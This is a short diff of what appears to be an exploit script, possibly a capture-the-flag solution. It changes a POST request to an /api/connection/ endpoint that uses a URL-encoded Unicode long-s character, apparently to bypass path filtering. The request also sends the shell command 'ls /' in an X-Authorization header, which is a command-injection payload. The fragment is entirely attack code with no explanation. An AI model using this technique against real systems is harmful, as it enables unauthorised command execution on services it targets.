@@ -104,7 +104,7 @@ def try_fd(fd):
         "username": "postgres",
         "password": "x",
     }
-    r = requests.post(f"http://{HOST}:{PORT}/api/connection/%C5%BFuctf",
+    r = requests.post(f"http://{HOST}:{PORT}/api/connection/%C5%BFervice",
                       json=payload, timeout=5,
                       headers={"X-Authorization": "ls /"})
     return fd, r.status_code, r.text[:200]
